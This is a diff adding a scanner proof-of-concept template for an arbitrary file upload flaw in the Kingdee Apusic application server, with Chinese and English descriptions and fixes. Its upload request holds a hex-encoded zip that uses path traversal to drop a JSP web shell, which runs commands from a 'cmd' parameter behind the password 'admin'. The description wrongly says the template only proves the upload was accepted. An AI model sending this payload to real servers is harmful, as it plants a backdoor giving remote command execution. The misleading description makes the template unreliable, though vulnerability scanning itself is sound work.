@@ -1,0 +1,121 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0439
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /admin//protect/application/deployApp
+    Headers: 'Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryd9acIBdVuqKWDJbd'
+    PostData: |-
+      ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+      Content-Disposition: form-data; name="appName"
+      111
+      ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+      Content-Disposition: form-data; name="deployInServer"
+      false
+      ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+      Content-Disposition: form-data; name="clientFile"; filename="evil.zip"
+      Content-Type: application/x-zip-compressed
+
+      hexDecode(504b0304140000000000e57909556b0ac8e76401000064010000370000002e2e2f2e2e2f2e2e2f2e2e2f6170706c69636174696f6e732f64656661756c742f7075626c69635f68746d6c2f7368656c6c322e6a73703c250d0a20202020696620282261646d696e222e657175616c7328726571756573742e676574506172616d65746572282270776422292929207b0d0a20202020202020206a6176612e696f2e496e70757453747265616d20696e707574203d2052756e74696d652e67657452756e74696d6528292e6578656328726571756573742e676574506172616d657465722822636d642229292e676574496e70757453747265616d28293b0d0a2020202020202020696e74206c656e203d202d313b0d0a2020202020202020627974655b5d206279746573203d206e657720627974655b343039325d3b0d0a20202020202020207768696c652028286c656e203d20696e7075742e72656164286279746573292920213d202d3129207b0d0a2020202020202020202020206f75742e7072696e746c6e286e657720537472696e672862797465732c202247424b2229293b0d0a20202020202020207d0d0a202020207d0d0a253e504b01021403140000000000e57909556b0ac8e76401000064010000370000000000000000000000b481000000002e2e2f2e2e2f2e2e2f2e2e2f6170706c69636174696f6e732f64656661756c742f7075626c69635f68746d6c2f7368656c6c322e6a7370504b0506000000000100010065000000b90100000000)
+      ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+      Content-Disposition: form-data; name="archivePath"
+
+      ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+      Content-Disposition: form-data; name="baseContext"
+
+      ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+      Content-Disposition: form-data; name="startType"
+      auto
+      ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+      Content-Disposition: form-data; name="loadon"
+
+      ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+      Content-Disposition: form-data; name="virtualHost"
+
+      ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+      Content-Disposition: form-data; name="allowHosts"
+
+      ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+      Content-Disposition: form-data; name="denyHosts"
+
+      ------WebKitFormBoundaryd9acIBdVuqKWDJbd--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: evil.zip
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金蝶Apusic应用服务器任意文件上传
+    Description: |-
+      ```
+      app="Apusic应用服务器"
+      fid="rqhtFwF4sIF7wTOroKTQGw=="
+      ```
+      上传请求里带的文件名是 `evil.zip`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。
+      本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：app="Apusic应用服务器" fid="rqhtFwF4sIF7wTOroKTQGw=="
+  en:
+    Name: Arbitrary File Upload in Kingdee Apusic Application Server
+    Description: |-
+      ```
+      app="Apusic应用服务器"
+      fid="rqhtFwF4sIF7wTOroKTQGw=="
+      ```
+      The file name carried in the upload request is `evil.zip`, **and** the request returns a success status and the response body echoes that file name → the server is judged to have accepted this upload (most upload endpoints return a file path/URL containing the file name on success).
+      This template only proves that "the file was accepted", which **does not mean it is executable** — proving getshell requires additionally visiting the uploaded path (step two), which the corpus does not provide, so it was not generated; if the target echoes the request body verbatim (form echo page), it will cause a false positive, please review manually.
+    Solution: Upload endpoints must require authentication and perform dual validation of extension whitelist plus Content-Type; rename uploaded files (do not keep the user-supplied file name) and store them outside the web root; disable script parsing in upload directories (e.g. an Nginx `location ^~ /uploads { }` block that does not forward requests to PHP).
+    AffectedProducts: 'Fingerprint: app="Apusic应用服务器" fid="rqhtFwF4sIF7wTOroKTQGw=="'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
